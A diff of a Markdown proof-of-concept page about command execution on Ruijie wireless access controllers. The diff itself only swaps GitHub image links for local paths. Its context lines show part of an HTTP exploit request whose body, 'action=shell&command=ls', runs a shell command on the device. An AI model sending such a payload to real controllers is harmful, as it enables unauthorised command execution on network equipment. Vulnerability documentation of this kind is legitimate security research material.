@@ -1,6 +1,6 @@
 ## 锐捷网络无线AC命令执行
 
-![image](https://github.com/wy876/POC/assets/139549762/0ce6bf97-7771-4cd9-aebe-d7e3b9670ddc)
+![image](images/k61Pb0ce6bf97-7771-4cd9-aebe-d7e3b9670ddc)
 
 ## poc
 ```
@@ -12,4 +12,4 @@ User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML,
 action=shell&command=ls
 ```
 
-![image](https://github.com/wy876/POC/assets/139549762/1e5644da-6ac6-4663-bf23-30371b69af52)
+![image](images/o6SX41e5644da-6ac6-4663-bf23-30371b69af52)
